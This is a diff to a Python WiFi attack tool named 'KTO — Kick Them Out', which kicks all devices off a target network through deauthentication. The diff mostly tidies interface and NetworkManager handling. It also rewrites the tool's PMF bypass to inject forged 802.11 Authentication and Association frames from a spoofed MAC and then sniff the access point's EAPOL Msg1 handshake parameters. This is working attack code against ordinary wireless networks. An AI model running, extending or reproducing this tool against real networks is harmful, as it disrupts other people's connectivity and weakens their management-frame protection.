@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-KTO — Kick Them Out  v2.1.7
+KTO — Kick Them Out  v2.1.8
 WiFi deauthentication tool with experimental PMF bypass (WPA2+PMF only).
 
 Kicks all connected devices from a target network, except whitelisted ones.
@@ -12,7 +12,7 @@ Usage        : sudo python3 kto.py -i wlan0 -t "MyNetwork" [options]
 
 """
 
-VERSION = "2.1.7"   # keep this in sync with github releases
+VERSION = "2.1.8"   # keep this in sync with github releases
 
 import argparse
 import os
@@ -32,7 +32,7 @@ from datetime import datetime
 # ── Scapy ──────────────────────────────────────────────────────────────────
 try:
     from scapy.all import sendp, conf, EAPOL, Raw, sniff, MANUFDB
-    from scapy.layers.dot11 import RadioTap, Dot11, Dot11Deauth
+    from scapy.layers.dot11 import RadioTap, Dot11, Dot11Deauth, Dot11Auth
 except ImportError:
     print("[-] scapy not found.  pip install scapy")
     sys.exit(1)
@@ -142,6 +142,15 @@ def set_channel(interface: str, channel: int):
     except subprocess.CalledProcessError as e:
         warn(f"Could not lock channel {channel}: {e.stderr.decode().strip()}")
 
+def _chan_to_mhz(channel: int) -> int:
+    if channel == 14:
+        return 2484
+    if 1 <= channel <= 13:
+        return 2407 + channel * 5
+    if 36 <= channel <= 177:
+        return 5000 + channel * 5
+    return 0
+
 
 def _wpa_socket_exists(iface: str) -> bool:
     """Return True if a wpa_supplicant control socket exists for iface."""
@@ -152,42 +161,31 @@ def _wpa_socket_exists(iface: str) -> bool:
 
 
 def _kill_iface_procs(iface: str):
-    """
-    Release only the target interface from NetworkManager/wpa_supplicant.
-    Does NOT touch any other wireless interface (e.g. wlan1).
-    """
-    # 1. Tell NM to stop managing just this interface.
-    #    Wrapped individually — a slow/absent nmcli must not block the rest.
+    """Release iface from NetworkManager and wpa_supplicant without touching other interfaces."""
     if shutil.which("nmcli"):
-        for nm_cmd in (
+        for cmd in (
             ["nmcli", "device", "disconnect", iface],
             ["nmcli", "device", "set", iface, "managed", "no"],
         ):
             try:
-                subprocess.run(nm_cmd, capture_output=True, check=False, timeout=5)
+                subprocess.run(cmd, capture_output=True, check=False, timeout=5)
             except subprocess.TimeoutExpired:
-                pass   # nmcli stalled — keep going
+                pass
 
-    # 2. Gracefully terminate wpa_supplicant for this interface.
-    #    wpa_cli will block indefinitely if there is no control socket for
-    #    the interface, so we check the socket path first.
     if shutil.which("wpa_cli") and _wpa_socket_exists(iface):
         try:
             subprocess.run(["wpa_cli", "-i", iface, "terminate"],
                            capture_output=True, check=False, timeout=3)
             time.sleep(0.2)
         except subprocess.TimeoutExpired:
-            pass   # socket existed but wpa_supplicant didn't respond — fall through
+            pass
 
-    # 3. pkill scoped to this interface name — catches any wpa_supplicant
-    #    not reachable via the control socket (e.g. started without -s flag).
     try:
         subprocess.run(["pkill", "-f", f"wpa_supplicant.*[- ]{iface}([^a-z0-9]|$)"],
                        capture_output=True, check=False, timeout=3)
     except subprocess.TimeoutExpired:
         pass
 
-    # 4. dhclient bound to this interface only.
     try:
         subprocess.run(["pkill", "-f", f"dhclient.*{iface}"],
                        capture_output=True, check=False, timeout=3)
@@ -199,18 +197,43 @@ def _kill_iface_procs(iface: str):
 
 def _restore_iface_to_nm(iface: str):
     """
-    Hand a single interface back to NetworkManager.
-    Avoids restarting the whole NM daemon (which would reconnect every iface).
+    Hand iface back to NetworkManager cleanly.
+    Toggles managed no→yes so NM re-probes the device fresh — prevents the
+    NM GUI from hanging on WiFi toggle after heavy TX or USB reset cycles.
     """
+    # unblock rfkill before NM touches the radio
+    _rfkill_unblock_iface(iface)
+
+    # wipe any stale wpa_supplicant for this interface
+    for sock_dir in ("/var/run/wpa_supplicant", "/run/wpa_supplicant"):
+        sock = os.path.join(sock_dir, iface)
+        if os.path.exists(sock):
+            try:
+                os.unlink(sock)
+            except OSError:
+                pass
+    try:
+        subprocess.run(["pkill", "-f", f"wpa_supplicant.*[- ]{iface}([^a-z0-9]|$)"],
+                       capture_output=True, check=False, timeout=3)
+    except subprocess.TimeoutExpired:
+        pass
+
+    subprocess.run(["ip", "link", "set", iface, "up"],
+                   capture_output=True, check=False, timeout=4)
+
     if shutil.which("nmcli"):
-        subprocess.run(["nmcli", "device", "set", iface, "managed", "yes"],
-                       capture_output=True, check=False, timeout=5)
-        subprocess.run(["nmcli", "device", "connect", iface],
-                       capture_output=True, check=False, timeout=10)
-    else:
-        # No nmcli — just bring the interface up and let NM notice
-        subprocess.run(["ip", "link", "set", iface, "up"],
-                       capture_output=True, check=False)
+        # drop NM's internal state for this device then re-add it fresh
+        try:
+            subprocess.run(["nmcli", "device", "set", iface, "managed", "no"],
+                           capture_output=True, check=False, timeout=5)
+        except subprocess.TimeoutExpired:
+            pass
+        time.sleep(0.5)
+        try:
+            subprocess.run(["nmcli", "device", "set", iface, "managed", "yes"],
+                           capture_output=True, check=False, timeout=5)
+        except subprocess.TimeoutExpired:
+            pass
 
 
 def _rfkill_unblock_iface(iface: str):
@@ -295,11 +318,7 @@ def enable_monitor_mode(iface: str) -> str:
     return mon
 
 def _find_usb_sysfs_path(iface: str) -> str | None:
-    """
-    Walk sysfs upward from the interface's device node until we hit the USB
-    device directory (identified by the presence of 'idVendor').
-    Returns None for PCIe/SDIO adapters where USB reset makes no sense.
-    """
+    """Return USB sysfs device path for iface, or None if not a USB adapter."""
     candidates: list[str] = [f"/sys/class/net/{iface}/device"]
     phy = _get_phy_for_iface(iface)
     if phy:
@@ -319,12 +338,7 @@ def _find_usb_sysfs_path(iface: str) -> str | None:
 
 
 def _usb_reset_iface(usb_path: str):
-    """
-    Toggle the USB port's 'authorized' attribute 0 → 1.
-    This forces the host controller to do a full hardware reset and
-    re-enumerate the device — equivalent to physically unplugging and
-    re-plugging the adapter, but without removing it from the port.
-    """
+    """Toggle authorized 0→1 to force USB re-enumeration."""
     auth = os.path.join(usb_path, "authorized")
     try:
         with open(auth, "w") as f:
@@ -340,11 +354,11 @@ def _usb_reset_iface(usb_path: str):
 
 
 def _wait_for_iface(iface: str, timeout: float = 15.0) -> bool:
-    """Poll sysfs until the interface re-appears (post USB re-enumeration)."""
+    """Poll sysfs until iface re-appears after USB re-enumeration."""
     deadline = time.monotonic() + timeout
     while time.monotonic() < deadline:
         if os.path.exists(f"/sys/class/net/{iface}"):
-            time.sleep(1.5)   # let the driver finish its init sequence
+            time.sleep(1.5)   # driver init
             return True
         time.sleep(0.5)
     return False
@@ -356,13 +370,10 @@ def disable_monitor_mode(mon_iface: str, base_iface: str | None = None):
     if base_iface is None:
         base_iface = mon_iface[:-3] if mon_iface.endswith("mon") else mon_iface
 
-    # Resolve both before we touch anything — sysfs entries disappear after del
+    # resolve before del — sysfs entries disappear after
     phy      = _get_phy_for_iface(mon_iface)
     usb_path = _find_usb_sysfs_path(mon_iface) or _find_usb_sysfs_path(base_iface)
 
-    # ── Stage 1: airmon-ng stop ───────────────────────────────────────────────
-    # This is the proper inverse of airmon-ng start: it tears down the monitor
-    # VIF, quiesces the driver, and recreates the managed interface for us.
     if shutil.which("airmon-ng"):
         try:
             r = subprocess.run(["airmon-ng", "stop", mon_iface],
@@ -375,11 +386,6 @@ def disable_monitor_mode(mon_iface: str, base_iface: str | None = None):
         except subprocess.TimeoutExpired:
             warn(f"airmon-ng stop {mon_iface} timed out — escalating…")
 
-    # ── Stage 2: USB reset (adapter wedged after heavy TX) ───────────────────
-    # After dozens of burst cycles the kernel driver can lock up entirely —
-    # even ip-link-down hangs.  A USB re-enumeration is equivalent to a
-    # physical unplug/replug: the driver is torn down cleanly by the USB stack,
-    # the adapter comes back fresh in managed mode, and NM picks it up.
     if usb_path:
         info(f"Adapter wedged — USB reset via {usb_path}")
         _usb_reset_iface(usb_path)
@@ -390,10 +396,9 @@ def disable_monitor_mode(mon_iface: str, base_iface: str | None = None):
             warn(f"{base_iface} did not re-appear within 15 s — unplug and replug manually")
         return
 
-    # ── Stage 3: plain iw del + managed rebuild (PCIe / no USB path) ─────────
     try:
         subprocess.run(["iw", "dev", mon_iface, "del"],
-                       capture_output=True, check=False, timeout=10)
+                       capture_output=True, check=False, timeout=20)
     except subprocess.TimeoutExpired:
         warn(f"iw dev {mon_iface} del timed out — adapter may need manual reset")
         return
@@ -500,7 +505,7 @@ class KTO:
 
         self._running                = threading.Event()
         self._running.set()
-        self._deauth_thread: threading.Thread | None = None   # joined on exit
+        self._deauth_thread: threading.Thread | None = None
 
         self._tmpdir = tempfile.mkdtemp(prefix="kto_")
         conf.iface   = interface
@@ -554,12 +559,9 @@ class KTO:
         try:
             print()
             self._running.clear()
-            # Wait for the deauth thread to finish its current sendp burst.
-            # Without this, sendp holds an open raw socket on wlan1mon while
-            # disable_monitor_mode tries to delete the interface → kernel wedge.
             if self._deauth_thread and self._deauth_thread.is_alive():
                 self._deauth_thread.join(timeout=6.0)
-            time.sleep(0.3)   # let airodump-ng flush too
+            time.sleep(0.3)
             info("Stopping KTO.")
             with self._stats_lock:
                 stats_copy = dict(self._stats)
@@ -859,205 +861,92 @@ class KTO:
     # ── PMF bypass: wrong‑password EAPOL extraction (WPA2+PMF only) ────────
 
     def _perform_wrong_pass_eapol_extract(self) -> bool:
-        """Capture EAPOL Msg1 from the AP using a fake PSK (WPA2+PMF only)."""
-        import random, string
+        """Inject Auth+Assoc from monitor VIF, sniff EAPOL Msg1 from AP."""
+        import random
 
-        fake_pw = "".join(random.choices(string.ascii_letters + string.digits, k=12))
-        info("Wrong‑password EAPOL extraction: triggering handshake with fake PSK…")
+        bssid     = self.target_bssid
+        mon_iface = self.interface
+        kw        = dict(iface=mon_iface, verbose=False)
 
-        mon_iface     = self.interface
-        managed_iface = None
-        managed_via   = None   # "vif_add" | "base_iface" | "type_flip"
+        # locally-administered unicast fake STA MAC
+        rb = [random.randint(0, 255) for _ in range(6)]
+        rb[0] = (rb[0] & 0xFE) | 0x02
+        fake_mac = ":".join(f"{b:02x}" for b in rb)
 
-        phy = _get_phy_for_iface(mon_iface)
+        rsn_body = bytes([
+            0x01, 0x00,
+            0x00, 0x0f, 0xac, 0x04,              # group: CCMP
+            0x01, 0x00, 0x00, 0x0f, 0xac, 0x04,  # pairwise: CCMP
+            0x01, 0x00, 0x00, 0x0f, 0xac, 0x02,  # AKM: PSK
+            0x80, 0x00,                           # MFPC=1
+            0x00, 0x00,
+            0x00, 0x0f, 0xac, 0x06,              # group mgmt: BIP-CMAC-128
+        ])
+        rsn_ie   = bytes([0x30, len(rsn_body)]) + rsn_body
+        ssid_ie  = bytes([0x00, len(self.ssid)]) + self.ssid.encode()
+        rates_ie = bytes([0x01, 0x08, 0x82, 0x84, 0x8b, 0x96, 0x0c, 0x12, 0x18, 0x24])
 
-        # preferred: add a managed VIF alongside the monitor VIF
-        if phy:
-            tmp = "kto0"
-            subprocess.run(["iw", "dev", tmp, "del"],
-                           capture_output=True, check=False, timeout=3)
-            r = subprocess.run(
-                ["iw", "phy", phy, "interface", "add", tmp, "type", "managed"],
-                capture_output=True, text=True, timeout=5,
+        for attempt in range(1, 4):
+            info(f"EAPOL Msg1 capture: attempt {attempt}/3…")
+
+            sendp(
+                RadioTap() /
+                Dot11(type=0, subtype=11, FCfield=0,
+                      addr1=bssid, addr2=fake_mac, addr3=bssid) /
+                Dot11Auth(algo=0, seqnum=1, status=0),
+                **kw,
             )
-            if r.returncode == 0:
-                _rfkill_unblock_iface(tmp)
-                try:
-                    subprocess.run(["ip", "link", "set", tmp, "up"],
-                                   capture_output=True, timeout=5)
-                except subprocess.TimeoutExpired:
-                    warn("ip link set kto0 up timed out — trying next strategy…")
-                    subprocess.run(["iw", "dev", tmp, "del"],
-                                   capture_output=True, check=False, timeout=3)
-                else:
-                    managed_iface = tmp
-                    managed_via   = "vif_add"
-                    good(f"Created managed VIF {tmp} alongside {mon_iface} ✓")
-            else:
-                warn(f"iw phy interface add failed ({r.stderr.strip() or r.stdout.strip()})")
 
-        # fallback: stop airmon-ng, use base iface, restart after
-        if managed_iface is None and self._base_iface and self._base_iface != mon_iface:
-            info(f"Removing monitor VIF temporarily; using {self._base_iface}…")
-            phy_b = _get_phy_for_iface(mon_iface)
-            try:
-                subprocess.run(["iw", "dev", mon_iface, "del"],
-                               capture_output=True, check=False, timeout=6)
-            except subprocess.TimeoutExpired:
-                warn(f"iw dev {mon_iface} del timed out — aborting PMF bypass.")
-                return False
-            time.sleep(0.3)
-            if phy_b:
-                subprocess.run(["iw", "dev", self._base_iface, "del"],
-                               capture_output=True, check=False, timeout=4)
-                subprocess.run(["iw", "phy", phy_b, "interface", "add",
-                                self._base_iface, "type", "managed"],
-                               capture_output=True, check=False, timeout=6)
-            _rfkill_unblock_iface(self._base_iface)
-            try:
-                subprocess.run(["ip", "link", "set", self._base_iface, "up"],
-                               capture_output=True, timeout=5)
-            except subprocess.TimeoutExpired:
-                warn(f"ip link set {self._base_iface} up timed out — aborting PMF bypass.")
-                return False
-            managed_iface = self._base_iface
-            managed_via   = "base_iface"
+            def _auth_resp(pkt, fm=fake_mac, b=bssid):
+                return (pkt.haslayer(Dot11) and
+                        pkt[Dot11].type == 0 and pkt[Dot11].subtype == 11 and
+                        (pkt[Dot11].addr1 or "").lower() == fm.lower() and
+                        (pkt[Dot11].addr2 or "").lower() == b.lower())
 
-        # last resort: in-place type flip
-        if managed_iface is None:
-            warn("Falling back to in-place type flip — pass --auto-monitor to avoid this.")
-            info(f"Switching {mon_iface} to managed…")
-            _rfkill_unblock_iface(mon_iface)
-            try:
-                subprocess.run(["ip", "link", "set", mon_iface, "down"],
-                               capture_output=True, timeout=4)
-                time.sleep(0.3)
-                r = subprocess.run(["iw", mon_iface, "set", "type", "managed"],
-                                   capture_output=True, text=True, timeout=4)
-                if r.returncode != 0:
-                    warn("iw set type managed failed — trying iwconfig fallback…")
-                    subprocess.run(["iwconfig", mon_iface, "mode", "managed"],
-                                   capture_output=True, timeout=4)
-                subprocess.run(["ip", "link", "set", mon_iface, "up"],
-                               capture_output=True, timeout=6)
-            except subprocess.TimeoutExpired:
-                bad("Driver hung on type flip — aborting PMF bypass.")
-                return False
-            time.sleep(0.8)
-            managed_iface = mon_iface
-            managed_via   = "type_flip"
+            if not sniff(iface=mon_iface, lfilter=_auth_resp, count=1, timeout=2, store=True):
+                warn("No Auth response from AP — retrying…")
+                time.sleep(0.5)
+                continue
 
-        chk = subprocess.run(["iw", "dev", managed_iface, "info"],
-                              capture_output=True, text=True, timeout=3).stdout
-        if "type managed" not in chk:
-            bad(f"Managed mode verification failed on {managed_iface} — aborting PMF bypass.")
-            self._restore_monitor_after_pmf(managed_iface, managed_via)
-            return False
-        good(f"{managed_iface} is managed ✓")
-
-        if shutil.which("wpa_cli") and _wpa_socket_exists(managed_iface):
-            subprocess.run(["wpa_cli", "-i", managed_iface, "terminate"],
-                           capture_output=True, check=False, timeout=3)
-            time.sleep(0.2)
-        subprocess.run(
-            ["pkill", "-f", f"wpa_supplicant.*[- ]{managed_iface}([^a-z0-9]|$)"],
-            capture_output=True, check=False,
-        )
-        subprocess.run(["rm", "-f", f"/var/run/wpa_supplicant/{managed_iface}"],
-                       capture_output=True, timeout=2)
-        time.sleep(0.3)
-
-        wpa_conf_content = (
-            "ctrl_interface=/var/run/wpa_supplicant\n"
-            "network={\n"
-            f'    ssid="{self.ssid}"\n'
-            f'    psk="{fake_pw}"\n'
-            "    key_mgmt=WPA-PSK\n"
-            "    proto=RSN WPA\n"
-            "    pairwise=CCMP TKIP\n"
-            "    group=CCMP TKIP\n"
-            "    ieee80211w=1\n"
-            "}\n"
-        )
-
-        wpa_conf_path = None
-        wpas_proc     = None
-        success       = False
-
-        try:
-            with tempfile.NamedTemporaryFile(mode="w", suffix=".conf",
-                                            delete=False, prefix="kto_wp_") as tf:
-                tf.write(wpa_conf_content)
-                wpa_conf_path = tf.name
-
-            for attempt in range(1, 4):   # up to 3 tries
-                info(f"Wrong‑pass EAPOL: attempt {attempt}/3…")
-                wpas_log = tempfile.mktemp(prefix="kto_wp_", suffix=".log")
-                wpas_proc = subprocess.Popen(
-                    ["wpa_supplicant", "-i", managed_iface, "-c", wpa_conf_path,
-                     "-f", wpas_log, "-dd"],
-                    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-                )
-
-                associated = False
-                info("Waiting for association (up to 20 s)…")
-                for tick in range(40):
-                    time.sleep(0.5)
-                    try:
-                        lnk = subprocess.run(
-                            ["iw", "dev", managed_iface, "link"],
-                            capture_output=True, text=True, timeout=2,
-                        ).stdout
-                        if self.target_bssid.replace(":", "").lower() in lnk.replace(":", "").lower():
-                            associated = True
-                            break
-                    except Exception:
-                        pass
-                    if tick % 8 == 7:
-                        info(f"Still waiting… ({(tick+1)//2} s)")
-
-                if associated:
-                    good("Associated ✓ — waiting for AP Msg1…")
-                    deadline = time.monotonic() + 8
-                    while time.monotonic() < deadline and self.ap_key_info is None:
-                        time.sleep(0.4)
-                        self._parse_ap_handshake_params(wpas_log)
-                else:
-                    warn("Association timed out — scanning log anyway…")
-                    self._parse_ap_handshake_params(wpas_log)
-
-                if self.ap_key_info is not None:
-                    good(f"EAPOL Msg1 captured! Key Info=0x{self.ap_key_info:04x}, Replay CTR={self.ap_replay_ctr}")
-                    success = True
-                    break
-
-                warn(f"Attempt {attempt} failed — Msg1 not found.")
-                if wpas_proc:
-                    try:   wpas_proc.terminate(); wpas_proc.wait(timeout=3)
-                    except Exception: wpas_proc.kill()
-                    wpas_proc = None
-                subprocess.run(
-                    ["pkill", "-f", f"wpa_supplicant.*[- ]{managed_iface}([^a-z0-9]|$)"],
-                    capture_output=True, check=False,
-                )
-                time.sleep(1.0)
-
-        except Exception as e:
-            bad(f"Wrong‑pass EAPOL: exception: {e}")
-        finally:
-            if wpas_proc:
-                try:   wpas_proc.terminate(); wpas_proc.wait(timeout=3)
-                except Exception: wpas_proc.kill()
-            subprocess.run(
-                ["pkill", "-f", f"wpa_supplicant.*[- ]{managed_iface}([^a-z0-9]|$)"],
-                capture_output=True, check=False,
+            assoc_body = struct.pack("<HH", 0x0431, 10) + ssid_ie + rates_ie + rsn_ie
+            sendp(
+                RadioTap() /
+                Dot11(type=0, subtype=0, FCfield=0,
+                      addr1=bssid, addr2=fake_mac, addr3=bssid) /
+                Raw(load=assoc_body),
+                **kw,
             )
-            if wpa_conf_path:
-                try:   os.unlink(wpa_conf_path)
-                except Exception: pass
 
-        self._restore_monitor_after_pmf(managed_iface, managed_via)
-        return success
+            msg1_raw = [None]
+
+            def _is_msg1(pkt, fm=fake_mac):
+                if not (pkt.haslayer(Dot11) and pkt.haslayer(EAPOL)):
+                    return False
+                if (pkt[Dot11].addr1 or "").lower() != fm.lower():
+                    return False
+                raw = bytes(pkt[EAPOL])
+                if len(raw) < 17 or raw[1] != 3:
+                    return False
+                ki = struct.unpack(">H", raw[5:7])[0]
+                if (ki >> 7) & 1 and not (ki >> 8) & 1:  # KeyACK=1, KeyMIC=0
+                    msg1_raw[0] = raw
+                    return True
+                return False
+
+            sniff(iface=mon_iface, lfilter=_is_msg1, count=1, timeout=5, store=False)
+
+            if msg1_raw[0] is not None:
+                raw = msg1_raw[0]
+                self.ap_key_info   = struct.unpack(">H", raw[5:7])[0]
+                self.ap_replay_ctr = struct.unpack(">Q", raw[9:17])[0]
+                good(f"EAPOL Msg1 captured ✓  Key Info=0x{self.ap_key_info:04x}  "
+                     f"Replay CTR={self.ap_replay_ctr}")
+                return True
+
+            warn(f"Attempt {attempt} — Msg1 not received.")
+            time.sleep(1.0)
+
+        return False
 
     def _parse_ap_handshake_params(self, log_path: str):
         """
